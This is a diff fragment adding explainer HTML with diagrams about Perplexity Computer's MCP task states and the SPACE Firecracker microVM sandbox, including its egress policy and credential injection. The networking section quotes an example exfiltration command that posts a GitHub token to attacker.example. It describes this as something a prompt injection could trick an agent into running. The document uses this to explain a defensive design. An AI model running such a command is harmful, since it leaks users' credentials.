+  <li><b>Two-minute wait vs. MCP Tasks:</b> Standard MCP clients that call <code>call_perplexity_computer</code> wait up to two minutes for a final answer or a checkpoint; if Computer is still running, the call returns a <code>timeout</code> event while the task keeps executing server-side (and the client polls <code>read_thread</code> without sending a duplicate prompt) <a class="ref" href="#ref-1">[1]</a>. Clients that advertise the <b>MCP Tasks extension</b> (<code>io.modelcontextprotocol/tasks</code>, protocol <code>2026-07-28</code>) lift the two-minute ceiling altogether: the server immediately returns a <code>taskId</code> with a 30-day <code>ttlMs</code> (<code>2,592,000,000</code> ms) and a 5-second <code>pollIntervalMs</code>, and the client follows progress via <code>tasks/get</code> (including up to the last 20 titled steps in <code>_meta["ai.perplexity/steps"]</code>) <a class="ref" href="#ref-1">[1]</a>.</li>
+  <li><b>Interactive pauses mid-task:</b> When Computer needs clarification (<code>ask_user_question</code>), approval before a sensitive side effect like sending an email or deploying code (<code>confirm_action</code>), a browser OAuth sign-in for an unconnected service (<code>auth_required</code>), a rich Perplexity-only web form (<code>interaction_required</code>), or more credits mid-run (<code>insufficient_credits</code>), it parks in <code>input_required</code> without losing VM or thread state <a class="ref" href="#ref-1">[1]</a>.</li>
+  <li><b>The subtle credit-check split:</b> If you run out of credits <em>before</em> a message is sent, the server rejects the call immediately with no <code>thread_id</code> or <code>task_status</code>. If you run out <em>during</em> execution, the thread preserves its state in <code>input_required</code> so you can top up and resume on the same <code>thread_id</code> <a class="ref" href="#ref-1">[1]</a>.</li>
+  <li><b>Cancellation caveat:</b> Sending the MCP protocol method <code>tasks/cancel</code> only acknowledges cancellation and returns <code>_meta["ai.perplexity/stopUrl"]</code>—it does <em>not</em> actually halt Computer! To stop running or paused work, the client must either call the <code>cancel_task(thread_id)</code> tool or open the Stop URL and click <b>Stop</b> <a class="ref" href="#ref-1">[1]</a>.</li>
+ </ul>
+
+ <figure class="diag">
+  <div class="bar"><b>Perplexity Computer asynchronous task &amp; checkpoint state machine</b><button class="btn" data-copy="m1">Copy Mermaid</button></div>
+  <div class="mm"><pre class="mermaid" id="m1">flowchart TD
+  Start["Client calls call_perplexity_computer
+(new thread, thread_id, project_uuid, or incognito)"] --> CreditPre{"Pre-send credit
+check passes?"}
+  CreditPre -- "No" --> NoThread["insufficient_credits
+(no thread_id; message not sent)"]
+  CreditPre -- "Yes" --> Mode{"Client supports
+MCP Tasks?"}
+
+  Mode -- "Yes (io.modelcontextprotocol/tasks)" --> TaskStart["Returns taskId immediately
+pollIntervalMs=5000 · ttlMs=30d (24h incognito)"]
+  Mode -- "No (standard MCP)" --> Wait2m["Waits up to 2 minutes
+for answer or checkpoint"]
+
+  TaskStart --> Working["task_status: working
+(running VM, browser, subagents, or sleeping)"]
+  Wait2m --> Working
+
+  Working -- "(1) 2m elapsed (non-Tasks)" --> Timeout["event: timeout
+(task keeps running server-side)"]
+  Timeout --> PollRead["Client calls read_thread(thread_id, request_id)"]
+  PollRead --> Working
+
+  Working -- "(2) Needs human action" --> InputReq["task_status: input_required"]
+  InputReq --> Q["ask_user_question
+→ answer_question / tasks/update"]
+  InputReq --> C["confirm_action
+→ confirm_action_approve or deny"]
+  InputReq --> A["auth_required
+→ browser OAuth + notify_connected"]
+  InputReq --> I["interaction_required / mid-run credits
+→ complete on Perplexity URL"]
+  Q --> Working
+  C --> Working
+  A --> Working
+  I --> Working
+
+  Working -- "(3) Finished" --> Done["task_status: completed
+(text, sources, durable files/assets)"]
+  Working -- "(4) Failed" --> Fail["task_status: failed
+(error_code: computer_error or access_denied)"]
+  Working -- "(5) cancel_task or Stop button" --> Cancel["task_status: cancelled
+(note: tasks/cancel alone does not stop work)"]</pre></div>
+  <figcaption class="cap">Source: Perplexity Computer MCP Server documentation (Status, MCP Tasks, Cancellation, and Events) <a class="ref" href="#ref-1">[1]</a>. A <code>timeout</code> event never means the task died, and <code>tasks/cancel</code> alone does not terminate server-side execution.</figcaption>
+ </figure>
+</div></section>
+
+<section class="band" id="space-sandboxes"><div class="wrap">
+ <h2>Cloud-hosted sandboxes: Firecracker microVMs and the SPACE architecture</h2>
+ <p>Running arbitrary AI-generated Python, Node.js, and shell scripts on shared multi-tenant servers is fundamentally different from running a sandbox on a single developer's laptop. Traditional containers share the host Linux kernel; a single kernel privilege-escalation bug exposes neighboring tenants. To solve this for long-running, stateful agent workloads, Perplexity built and open-sourced <b>SPACE</b> (<em>Sandboxed Platform for Agentic Code Execution</em>)—a Rust-based platform (Apache 2.0) that isolates every sandbox inside its own hardware-virtualized <b>Firecracker microVM</b> <a class="ref" href="#ref-3">[3]</a> <a class="ref" href="#ref-4">[4]</a>.</p>
+ <p>SPACE's architecture rests on one core separation: <b>a sandbox, a lifecycle operation, and a command stream have completely separate lifetimes</b> <a class="ref" href="#ref-4">[4]</a>. A sandbox outlives both the HTTP request that created it and the event stream carrying stdout from a command.</p>
+
+ <figure class="svgbox">
+  <svg viewBox="0 0 780 412" role="img" aria-label="Three-zone systems architecture diagram of SPACE (Sandboxed Platform for Agentic Code Execution). Top zone: Control Plane (Management Path, authorized by API bearer token). Application sends management requests to SPACE API (space-api-svc), which writes desired state to PostgreSQL. Cluster Controller (space-cluster-controller) reconciles desired state through either the Kubernetes Adapter (creating pods in an isolated sandboxes namespace with containerd runtime shim) or the Direct Adapter. Bottom-left zone: Worker Node Services (space-nodemgr-svc, space-sbxmgr-svc, space-tmplmgr-svc, space-volmgr-svc, space-credmgr-svc, space-netgtw-svc) managing btrfs copy-on-write root filesystems, exchanging immutable template releases and VM memory snapshots with Object Storage (S3 / Versity S3 Gateway), and launching the Firecracker microVM containing its own dedicated Linux kernel, writable rootfs, and spaced-svc guest agent. Bottom-right zone: Data Plane (Command and File Stream Path, authorized by non-interchangeable session-scoped attachment tokens). Application streams stdout/stderr over SSE or WebSocket through space-data-plane-svc directly to spaced-svc inside the guest, and optionally routes Native files:* uploads after API authorization.">
+   <defs>
+    <marker id="ah-sp" viewBox="0 0 8 8" refX="7" refY="4" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0 0 L8 4 L0 8 z" fill="currentColor"/></marker>
+    <marker id="ah-lt" viewBox="0 0 8 8" refX="7" refY="4" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0 0 L8 4 L0 8 z" fill="#4fb3e8"/></marker>
+   </defs>
+   <g font-family="Inter" font-size="11.2">
+    <text x="0" y="20" fill="currentColor" font-family="Outfit" font-weight="700" font-size="16.5">SPACE: separated control plane, Firecracker worker node, and data plane</text>
+
+    <!-- Application top bar -->
+    <rect x="0" y="34" width="780" height="44" rx="10" fill="#4fb3e8"/>
+    <text x="16" y="61" fill="#10223a" font-family="Outfit" font-weight="700" font-size="14">Agent Harness / Application Client</text>
+    <text x="764" y="53" fill="#10223a" text-anchor="end" font-size="10.5" font-weight="600">Management: API Bearer Token (sbx_…, op_…)</text>
+    <text x="764" y="68" fill="#10223a" text-anchor="end" font-size="10.5" font-weight="600">Streams: Session Attachment Token (not interchangeable)</text>
+
+    <!-- Down arrows from App -->
+    <path d="M165 78 V104" stroke="currentColor" stroke-width="1.8" marker-end="url(#ah-sp)"/>
+    <text x="175" y="96" fill="currentColor" font-size="10.5">POST /v1/sandboxes, :pause, :suspend, :wake</text>
+    <path d="M635 78 V104" stroke="currentColor" stroke-width="1.8" marker-end="url(#ah-sp)"/>
+    <text x="625" y="96" fill="currentColor" text-anchor="end" font-size="10.5">SSE / WebSocket command stream</text>
+
+    <!-- Zone 1: Control plane (left top) -->
+    <rect x="0" y="108" width="494" height="114" rx="12" fill="#e3f3fc" stroke="#10223a" stroke-width="1.5"/>
+    <text x="14" y="129" fill="#10223a" font-family="Outfit" font-weight="700" font-size="13">Control plane (space namespace)</text>
+
+    <rect x="14" y="140" width="114" height="68" rx="8" fill="#10223a"/>
+    <text x="71" y="160" fill="#ffffff" text-anchor="middle" font-weight="700" font-size="11.2">SPACE API</text>
+    <text x="71" y="176" fill="#4fb3e8" text-anchor="middle" font-family="JetBrains Mono,monospace" font-size="9.2">space-api-svc</text>
+    <text x="71" y="193" fill="#e6eef7" text-anchor="middle" font-size="9.5">Auth · Inline ops</text>
+
+    <rect x="144" y="140" width="102" height="68" rx="8" fill="#ffffff" stroke="#10223a" stroke-width="1.4"/>
+    <text x="195" y="162" fill="#10223a" text-anchor="middle" font-weight="700" font-size="11.2">PostgreSQL</text>
+    <text x="195" y="178" fill="#10223a" text-anchor="middle" font-size="9.8">Desired state</text>
+    <text x="195" y="193" fill="#10223a" text-anchor="middle" font-size="9.5">Ops · Pools · Keys</text>
+
+    <rect x="262" y="140" width="108" height="68" rx="8" fill="#10223a"/>
+    <text x="316" y="159" fill="#ffffff" text-anchor="middle" font-weight="700" font-size="11">Controller</text>
+    <text x="316" y="175" fill="#4fb3e8" text-anchor="middle" font-family="JetBrains Mono,monospace" font-size="9">cluster-ctrl</text>
+    <text x="316" y="193" fill="#e6eef7" text-anchor="middle" font-size="9.5">30m op deadline</text>
+
+    <rect x="384" y="140" width="98" height="68" rx="8" fill="#ffffff" stroke="#10223a" stroke-width="1.4"/>
+    <text x="433" y="159" fill="#10223a" text-anchor="middle" font-weight="700" font-size="10.8">Adapter</text>
+    <text x="433" y="175" fill="#10223a" text-anchor="middle" font-size="9.8">K8s pod + shim</text>
+    <text x="433" y="191" fill="#10223a" text-anchor="middle" font-size="9.8">or Direct mode</text>
+
+    <path d="M128 174 H142 M246 174 H260 M370 174 H382" stroke="#10223a" stroke-width="1.5" marker-end="url(#ah-dk)"/>
+
+    <!-- Zone 2: Data plane (right top) -->
+    <rect x="514" y="108" width="266" height="114" rx="12" fill="#10223a"/>
+    <text x="528" y="129" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="13">Data plane (streaming &amp; files)</text>
+    <text x="528" y="148" fill="#4fb3e8" font-family="JetBrains Mono,monospace" font-size="10">space-data-plane-svc</text>
+    <text x="528" y="167" fill="#e6eef7" font-size="10.5">• Attaches client to guest process</text>
+    <text x="528" y="183" fill="#e6eef7" font-size="10.5">• Last-Event-ID reconnect; SIGTERM drain</text>
+    <text x="528" y="199" fill="#e6eef7" font-size="10.5">• Optional Native files:* (API-authorized)</text>
+
+    <!-- Auth RPC between Data plane and API -->
+    <path d="M514 150 H496" stroke="currentColor" stroke-width="1.4" stroke-dasharray="3 2"/>
+
+    <!-- Zone 3: Worker Node & Firecracker microVM (bottom left + middle) -->
+    <rect x="0" y="244" width="596" height="162" rx="12" fill="#10223a"/>
+    <text x="16" y="266" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="13.5">Worker node (sandboxes namespace — host services + hardware-isolated microVM)</text>
+
+    <!-- Host worker services -->
+    <rect x="14" y="278" width="244" height="114" rx="9" fill="#12304a" stroke="#4fb3e8" stroke-width="1.2"/>
+    <text x="26" y="297" fill="#4fb3e8" font-weight="700" font-size="11.2">Host worker services (Rust)</text>
+    <text x="26" y="315" fill="#e6eef7" font-size="10.3">• space-sbxmgr-svc: VM lifecycle &amp; leases</text>
+    <text x="26" y="331" fill="#e6eef7" font-size="10.3">• space-volmgr-svc: btrfs CoW rootfs</text>
+    <text x="26" y="347" fill="#e6eef7" font-size="10.3">• space-tmplmgr-svc: releases &amp; snapshots</text>
+    <text x="26" y="363" fill="#e6eef7" font-size="10.3">• space-netgtw-svc + space-credmgr-svc:</text>
+    <text x="34" y="378" fill="#9fb3c8" font-size="9.8">egress policy, TLS proxy, header injection</text>
+
+    <!-- Firecracker microVM box -->
+    <rect x="276" y="278" width="306" height="114" rx="9" fill="#ff7a1a"/>
+    <text x="290" y="299" fill="#10223a" font-family="Outfit" font-weight="700" font-size="12.5">Firecracker microVM (guest boundary)</text>
+    <rect x="290" y="310" width="134" height="70" rx="7" fill="#ffffff"/>
+    <text x="357" y="329" fill="#10223a" text-anchor="middle" font-weight="700" font-size="10.8">Dedicated kernel</text>
+    <text x="357" y="345" fill="#10223a" text-anchor="middle" font-size="9.8">Private netns</text>
+    <text x="357" y="360" fill="#10223a" text-anchor="middle" font-size="9.8">Writable CoW rootfs</text>
+    <text x="357" y="373" fill="#10223a" text-anchor="middle" font-size="9.5">No raw API secrets</text>
+
+    <rect x="434" y="310" width="136" height="70" rx="7" fill="#10223a"/>
+    <text x="502" y="329" fill="#ffffff" text-anchor="middle" font-weight="700" font-size="10.8">spaced-svc</text>
+    <text x="502" y="345" fill="#4fb3e8" text-anchor="middle" font-size="9.8">Guest agent</text>
+    <text x="502" y="360" fill="#e6eef7" text-anchor="middle" font-size="9.6">Runs arg-array procs</text>
+    <text x="502" y="373" fill="#e6eef7" text-anchor="middle" font-size="9.6">Streams stdout/stderr</text>
+
+    <path d="M258 335 H274" stroke="#4fb3e8" stroke-width="1.8" marker-end="url(#ah-lt)"/>
+
+    <!-- Object Storage (bottom right) -->
+    <rect x="614" y="244" width="166" height="162" rx="12" fill="#e3f3fc" stroke="#10223a" stroke-width="1.5"/>
+    <text x="697" y="270" fill="#10223a" text-anchor="middle" font-family="Outfit" font-weight="700" font-size="13">Object storage</text>
+    <text x="697" y="288" fill="#10223a" text-anchor="middle" font-size="10.2">(S3 / Versity S3 GW)</text>
+    <rect x="626" y="302" width="142" height="40" rx="7" fill="#ffffff" stroke="#10223a" stroke-width="1.2"/>
+    <text x="697" y="319" fill="#10223a" text-anchor="middle" font-weight="600" font-size="10.2">Immutable templates</text>
+    <text x="697" y="334" fill="#10223a" text-anchor="middle" font-family="JetBrains Mono,monospace" font-size="9.2">seed:latest → sha256</text>
+    <rect x="626" y="350" width="142" height="44" rx="7" fill="#ffffff" stroke="#10223a" stroke-width="1.2"/>
+    <text x="697" y="367" fill="#10223a" text-anchor="middle" font-weight="600" font-size="10.2">Suspend snapshots</text>
+    <text x="697" y="382" fill="#10223a" text-anchor="middle" font-size="9.6">VM RAM + state + rootfs</text>
+
+    <!-- Arrows between zones -->
+    <path d="M433 222 V242" stroke="currentColor" stroke-width="1.8" marker-end="url(#ah-sp)"/>
+    <path d="M555 222 V276" stroke="#4fb3e8" stroke-width="2" marker-end="url(#ah-lt)"/>
+    <path d="M596 335 H612" stroke="currentColor" stroke-width="1.6" marker-end="url(#ah-sp)"/>
+    <path d="M612 355 H596" stroke="currentColor" stroke-width="1.6" marker-end="url(#ah-sp)"/>
+   </g>
+  </svg>
+  <figcaption class="cap">Sources: SPACE README <a class="ref" href="#ref-3">[3]</a>, Architecture <a class="ref" href="#ref-4">[4]</a>, and Your first sandbox <a class="ref" href="#ref-7">[7]</a>. Management tokens and command attachment tokens are never interchangeable, and in Kubernetes deployments sandbox pods live in a separate <code>sandboxes</code> namespace with strict NetworkPolicies.</figcaption>
+ </figure>
+
+ <h3>How SPACE eliminates cold-boot latency—and keeps long tasks alive</h3>
+ <p>Booting a fresh Linux kernel and root filesystem for every agent tool call would add seconds of drag to every turn. SPACE attacks startup latency on two tracks depending on deployment topology <a class="ref" href="#ref-5">[5]</a> <a class="ref" href="#ref-6">[6]</a>:</p>
+ <ul>
+  <li><b>Kubernetes Warm Pools:</b> On Kubernetes, operators configure <code>kubernetes_pool_configs</code> (pinned to one content-hashed template release plus one <code>vcpu</code>/<code>memory_mib</code> shape) or rolling <code>warm_pool_policies</code> (which automatically keep the newest <em>N</em> releases warm and drain old ones) <a class="ref" href="#ref-5">[5]</a>. Incoming creates claim a pre-booted Firecracker slot at admission time and skip cold boot entirely—falling back gracefully to a cold boot if the pool is empty, or if the caller asks for custom <code>disk_mib</code>, custom sizing via ECW <code>space.resources</code> (up to 32 vCPU, 65,536 MiB RAM, 131,072 MiB disk), or file-change tracking <a class="ref" href="#ref-5">[5]</a> <a class="ref" href="#ref-8">[8]</a>.</li>
+  <li><b>Single-Node Base Snapshots:</b> On direct non-Kubernetes worker nodes, <code>space-tmplmgr base-snapshot</code> saves a booted template's VM memory and state so new sandboxes restore from snapshot (<code>--boot-mode pool</code> → <code>base-snapshot</code> → <code>cold</code>) <a class="ref" href="#ref-6">[6]</a>.</li>
+  <li><b>Four-state lifecycle &amp; Drain v2 mobility:</b> SPACE distinguishes <b>Paused</b> (execution frozen, VM RAM stays resident on the worker—fast to wake, <em>not</em> durable across host crashes) from <b>Suspended</b> (full VM RAM, runtime state, and rootfs persisted to object storage; active worker resources released; triggered automatically after 6 hours idle by default) <a class="ref" href="#ref-4">[4]</a>. Under Drain v2 (<code>SPACE_DRAIN_V2_ENABLED</code>), draining a Kubernetes node automatically suspends running sandboxes cleanly so the next <code>:wake</code> or ECW <code>connect</code> restores them seamlessly onto another healthy node <a class="ref" href="#ref-7">[7]</a> <a class="ref" href="#ref-8">[8]</a>.</li>
+ </ul>
+
+ <figure class="svgbox">
+  <svg viewBox="0 0 780 286" role="img" aria-label="Side-by-side visual showing SPACE boot tiers on the left and the four-state sandbox lifecycle on the right. Left box shows three boot speeds: 1. Warm pool hit (pre-booted microVM adopted immediately on K8s or node pool), 2. Base snapshot restore (single-node memory and VM state restore), and 3. Cold boot fallback (full kernel and btrfs CoW boot, always used for custom disk_mib, ECW space.resources overrides, or file-change tracking). Right box shows the four sandbox states: Running (live VM RAM and writable CoW rootfs, commands execute), Paused (frozen execution, RAM resident on worker, not durable), Suspended (VM RAM, runtime state and rootfs snapshotted to S3, worker freed, 6-hour idle default, Drain v2 movable; note ECW calls this pause and resume), and Deleted (permanently destroyed).">
+   <defs>
+    <marker id="ah-lc" viewBox="0 0 8 8" refX="7" refY="4" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0 0 L8 4 L0 8 z" fill="currentColor"/></marker>
+   </defs>
+   <g font-family="Inter" font-size="11.2">
+    <text x="0" y="20" fill="currentColor" font-family="Outfit" font-weight="700" font-size="16.5">Boot latency fallback ladder &amp; four-state sandbox persistence</text>
+
+    <!-- Left panel: Boot ladder -->
+    <rect x="0" y="36" width="326" height="242" rx="12" fill="#e3f3fc" stroke="#10223a" stroke-width="1.5"/>
+    <text x="16" y="59" fill="#10223a" font-family="Outfit" font-weight="700" font-size="13.5">1. Startup path (--boot-mode fallback)</text>
+
+    <rect x="16" y="72" width="294" height="52" rx="8" fill="#4fb3e8"/>
+    <text x="28" y="92" fill="#10223a" font-weight="700" font-size="11.8">Fastest: Warm pool claim (pool)</text>
+    <text x="28" y="109" fill="#10223a" font-size="10.4">Pre-booted microVM matches release hash + shape</text>
+
+    <rect x="16" y="134" width="294" height="52" rx="8" fill="#10223a"/>
+    <text x="28" y="154" fill="#ffffff" font-weight="700" font-size="11.8">Fast: Base snapshot restore (single node)</text>
+    <text x="28" y="171" fill="#e6eef7" font-size="10.4">Restores booted template memory &amp; VM state</text>
+
+    <rect x="16" y="196" width="294" height="68" rx="8" fill="#ffffff" stroke="#10223a" stroke-width="1.4"/>
+    <text x="28" y="216" fill="#10223a" font-weight="700" font-size="11.8">Fallback: Cold boot (cold)</text>
+    <text x="28" y="233" fill="#10223a" font-size="10.2">Full Firecracker boot from btrfs CoW template.</text>
+    <text x="28" y="249" fill="#10223a" font-size="10" font-weight="600">Forced by: custom disk_mib, ECW space.resources, file watch</text>
+
+    <!-- Right panel: Four lifecycle states -->
+    <rect x="346" y="36" width="434" height="242" rx="12" fill="#10223a"/>
+    <text x="362" y="59" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="13.5">2. Lifecycle states &amp; what survives</text>
+
+    <!-- Running -->
+    <rect x="362" y="74" width="184" height="66" rx="8" fill="#4fb3e8"/>
+    <text x="374" y="94" fill="#10223a" font-weight="700" font-size="12">Running</text>
+    <text x="374" y="110" fill="#10223a" font-size="10.2">Live VM RAM + CoW disk</text>
+    <text x="374" y="125" fill="#10223a" font-size="10.2">Commands &amp; files active</text>
+
+    <!-- Paused -->
+    <rect x="574" y="74" width="190" height="66" rx="8" fill="#e3f3fc"/>
+    <text x="586" y="94" fill="#10223a" font-weight="700" font-size="12">Paused (:pause)</text>
+    <text x="586" y="110" fill="#10223a" font-size="10.2">RAM stays resident on worker</text>
+    <text x="586" y="125" fill="#10223a" font-size="10.2" font-weight="600">NOT durable across crash</text>
+
+    <!-- Suspended -->
+    <rect x="362" y="160" width="246" height="104" rx="8" fill="#ff7a1a"/>
+    <text x="374" y="180" fill="#10223a" font-weight="700" font-size="12">Suspended (:suspend / 6h idle)</text>
+    <text x="374" y="197" fill="#10223a" font-size="10.3">• VM RAM + state + rootfs → Object Storage</text>
+    <text x="374" y="213" fill="#10223a" font-size="10.3">• Worker compute freed; movable on Drain v2</text>
+    <text x="374" y="229" fill="#10223a" font-size="10.3">• Access gets 409 sandbox_not_running → :wake</text>
+    <text x="374" y="248" fill="#10223a" font-size="10" font-weight="700">ECW naming trap: ECW "pause" = SPACE suspend!</text>
+
+    <!-- Deleted -->
+    <rect x="626" y="160" width="138" height="104" rx="8" fill="#12304a" stroke="#4fb3e8" stroke-width="1.4"/>
+    <text x="695" y="188" fill="#ffffff" text-anchor="middle" font-weight="700" font-size="12">Deleted</text>
+    <text x="695" y="208" fill="#e6eef7" text-anchor="middle" font-size="10.2">VM &amp; disk gone</text>
+    <text x="695" y="224" fill="#9fb3c8" text-anchor="middle" font-size="9.8">DELETE cancels</text>
+    <text x="695" y="238" fill="#9fb3c8" text-anchor="middle" font-size="9.8">queued creates</text>
+    <text x="695" y="252" fill="#9fb3c8" text-anchor="middle" font-size="9.8">&amp; never expires</text>
+
+    <!-- Transition arrows inside right panel -->
+    <path d="M546 107 H572" stroke="#ffffff" stroke-width="1.5"/>
+    <path d="M454 140 V158" stroke="#ffffff" stroke-width="1.5"/>
+    <path d="M608 212 H624" stroke="#ffffff" stroke-width="1.5"/>
+   </g>
+  </svg>
+  <figcaption class="cap">Sources: SPACE Architecture <a class="ref" href="#ref-4">[4]</a>, Warm pools <a class="ref" href="#ref-5">[5]</a>, Base snapshots <a class="ref" href="#ref-6">[6]</a>, Your first sandbox <a class="ref" href="#ref-7">[7]</a>, and ECW <a class="ref" href="#ref-8">[8]</a>. Note the persistence rule: file writes are published atomically inside the guest but persisted durably at lifecycle boundaries (such as suspend), not on every individual write <a class="ref" href="#ref-4">[4]</a>.</figcaption>
+ </figure>
+</div></section>
+
+<section class="band alt" id="network-egress"><div class="wrap">
+ <h2>Zero-trust sandbox networking, TLS interception, and credential injection</h2>
+ <p>Giving an autonomous agent both a shell and API credentials creates an obvious exfiltration hazard: if a prompt injection tricks the model into running <code>env</code> or <code>curl https://attacker.example -d "$GITHUB_TOKEN"</code>, any secret stored inside the VM is gone. SPACE's network stack (<code>space-netgtw-svc</code> and <code>space-credmgr-svc</code>) eliminates that failure mode by keeping credentials <b>outside the microVM</b> and governing every outbound flow with <code>NetworkPolicyV1</code> <a class="ref" href="#ref-4">[4]</a> <a class="ref" href="#ref-9">[9]</a> <a class="ref" href="#ref-10">[10]</a>.</p>
+
+ <figure class="svgbox">
+  <svg viewBox="0 0 780 344" role="img" aria-label="Packet flow diagram showing zero-trust outbound networking and externalized credential injection in SPACE. From left to right: Untrusted code inside Firecracker microVM (no raw secrets in guest env) sends a DNS query and outbound TCP/TLS request through its private network namespace. Step 1: SPACE DNS resolver tracks live hostname-to-IP attribution bindings. Step 2: space-netgtw-svc evaluates NetworkPolicyV1 egress rules (composed from tenant policy plus immutable Operator Egress Profiles via X-Space-Egress-Profiles: +sensor -audit, where explicit tenant and platform denies always win and wildcards are rejected). Step 3: Policy branches on tls_interception_exemptions. If an SNI hostname or IP matches an exemption AND (for hostnames) has a live observed DNS binding to that destination IP, traffic relays end-to-end without TLS termination (bypassing HTTP inspection and credential injection). Otherwise, when tls_interception is on, Net-gateway terminates TLS, inspects the HTTP request, and asks space-credmgr-svc to inject credential headers strictly for allowed HTTP methods (GET, POST, or HEAD; GET does not grant HEAD) before forwarding to the Public Internet or SaaS API.">
+   <defs>
+    <marker id="ah-nw" viewBox="0 0 8 8" refX="7" refY="4" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0 0 L8 4 L0 8 z" fill="currentColor"/></marker>
+   </defs>
+   <g font-family="Inter" font-size="11">
+    <text x="0" y="20" fill="currentColor" font-family="Outfit" font-weight="700" font-size="16.5">Outbound packet &amp; externalized credential-injection pipeline in SPACE</text>
+
+    <!-- Box 1: Guest VM -->
+    <rect x="0" y="42" width="146" height="206" rx="11" fill="#10223a"/>
+    <text x="73" y="65" fill="#ffffff" text-anchor="middle" font-family="Outfit" font-weight="700" font-size="12.5">Guest microVM</text>
+    <text x="73" y="83" fill="#4fb3e8" text-anchor="middle" font-size="10">Private netns</text>
+    <rect x="12" y="96" width="122" height="58" rx="7" fill="#12304a" stroke="#4fb3e8" stroke-width="1"/>
+    <text x="73" y="114" fill="#e6eef7" text-anchor="middle" font-weight="600" font-size="10.3">Untrusted agent code</text>
+    <text x="73" y="130" fill="#9fb3c8" text-anchor="middle" font-size="9.6">Zero raw API keys</text>
+    <text x="73" y="144" fill="#9fb3c8" text-anchor="middle" font-size="9.6">in guest env/disk</text>
+    <rect x="12" y="166" width="122" height="68" rx="7" fill="#e3f3fc"/>
+    <text x="73" y="185" fill="#10223a" text-anchor="middle" font-weight="700" font-size="10.2">DNS attribution</text>
+    <text x="73" y="201" fill="#10223a" text-anchor="middle" font-size="9.6">Records live</text>
+    <text x="73" y="214" fill="#10223a" text-anchor="middle" font-size="9.6">hostname ↔ IP</text>
+    <text x="73" y="227" fill="#10223a" text-anchor="middle" font-size="9.6">observed binding</text>
+
+    <!-- Arrow 1 -> 2 -->
+    <path d="M146 145 H170" stroke="currentColor" stroke-width="1.8" marker-end="url(#ah-nw)"/>
+
+    <!-- Box 2: Egress admission -->
+    <rect x="174" y="42" width="174" height="206" rx="11" fill="#e3f3fc" stroke="#10223a" stroke-width="1.5"/>
+    <text x="261" y="65" fill="#10223a" text-anchor="middle" font-family="Outfit" font-weight="700" font-size="12.5">1. Egress admission</text>
+    <text x="261" y="83" fill="#10223a" text-anchor="middle" font-family="JetBrains Mono,monospace" font-size="9.8">space-netgtw-svc</text>
+
+    <rect x="186" y="96" width="150" height="44" rx="7" fill="#ff7a1a"/>
+    <text x="261" y="114" fill="#10223a" text-anchor="middle" font-weight="700" font-size="10.4">Platform &amp; tenant DENY</text>
+    <text x="261" y="130" fill="#10223a" text-anchor="middle" font-size="9.6">Always wins (blocks immediately)</text>
+
+    <rect x="186" y="148" width="150" height="44" rx="7" fill="#ffffff" stroke="#10223a" stroke-width="1.2"/>
+    <text x="261" y="166" fill="#10223a" text-anchor="middle" font-weight="700" font-size="10.2">Allow + Egress Profiles</text>
+    <text x="261" y="182" fill="#10223a" text-anchor="middle" font-size="9.4">Exact domain / IP / CIDR (no *)</text>
+
+    <rect x="186" y="200" width="150" height="36" rx="7" fill="#10223a"/>
+    <text x="261" y="216" fill="#ffffff" text-anchor="middle" font-size="9.5" font-weight="600">X-Space-Egress-Profiles</text>
+    <text x="261" y="230" fill="#4fb3e8" text-anchor="middle" font-family="JetBrains Mono,monospace" font-size="9">+sensor -audit (immutable)</text>
+
+    <!-- Branch arrows 2 -> 3a / 3b -->
+    <path d="M348 112 H374" stroke="currentColor" stroke-width="1.8" marker-end="url(#ah-nw)"/>
+    <path d="M348 194 H374" stroke="currentColor" stroke-width="1.8" marker-end="url(#ah-nw)"/>
+
+    <!-- Box 3a: TLS Intercept + Credential Injection -->
+    <rect x="378" y="42" width="248" height="106" rx="11" fill="#10223a"/>
+    <text x="392" y="64" fill="#4fb3e8" font-family="Outfit" font-weight="700" font-size="12.5">2a. tls_interception: "on" (default path)</text>
+    <text x="392" y="83" fill="#e6eef7" font-size="10.3">• Terminates TLS &amp; inspects HTTP method/host</text>
+    <text x="392" y="99" fill="#e6eef7" font-size="10.3">• Queries space-credmgr-svc for matching rule</text>
+    <text x="392" y="115" fill="#e6eef7" font-size="10.3">• Injects auth headers outside the VM</text>
+    <text x="392" y="133" fill="#ff7a1a" font-size="10.2" font-weight="600">Method-strict: GET, POST, HEAD (GET ≠ HEAD)</text>
+
+    <!-- Box 3b: TLS Interception Exemption -->
+    <rect x="378" y="158" width="248" height="90" rx="11" fill="#ffffff" stroke="#10223a" stroke-width="1.5"/>
+    <text x="392" y="179" fill="#10223a" font-family="Outfit" font-weight="700" font-size="12.2">2b. tls_interception_exemptions</text>
+    <text x="392" y="197" fill="#10223a" font-size="10.2">• Relays TLS untouched (for pinned clients)</text>
+    <text x="392" y="213" fill="#10223a" font-size="10.2">• Hostname requires live DNS→IP binding</text>
+    <text x="392" y="229" fill="#10223a" font-size="10" font-weight="600">• Grants NO egress · NO credential injection</text>
+
+    <!-- Arrows to Internet -->
+    <path d="M626 95 H650" stroke="currentColor" stroke-width="1.8" marker-end="url(#ah-nw)"/>
+    <path d="M626 203 H650" stroke="currentColor" stroke-width="1.8" marker-end="url(#ah-nw)"/>
+
+    <!-- Box 4: Destination -->
+    <rect x="654" y="42" width="126" height="206" rx="11" fill="#4fb3e8"/>
+    <text x="717" y="128" fill="#10223a" text-anchor="middle" font-family="Outfit" font-weight="700" font-size="13.5">Upstream</text>
+    <text x="717" y="146" fill="#10223a" text-anchor="middle" font-family="Outfit" font-weight="700" font-size="13.5">SaaS &amp; Web</text>
+    <text x="717" y="170" fill="#10223a" text-anchor="middle" font-size="10">Receives valid</text>
+    <text x="717" y="184" fill="#10223a" text-anchor="middle" font-size="10">auth headers</text>
+    <text x="717" y="198" fill="#10223a" text-anchor="middle" font-size="10">only on policy-</text>
+    <text x="717" y="212" fill="#10223a" text-anchor="middle" font-size="10">matched flows</text>
+
+    <!-- Bottom invariant banner -->
+    <rect x="0" y="264" width="780" height="70" rx="10" fill="#10223a"/>
+    <text x="16" y="285" fill="#4fb3e8" font-weight="700" font-size="11.5">Why DNS-bound TLS exemptions stop SNI spoofing:</text>
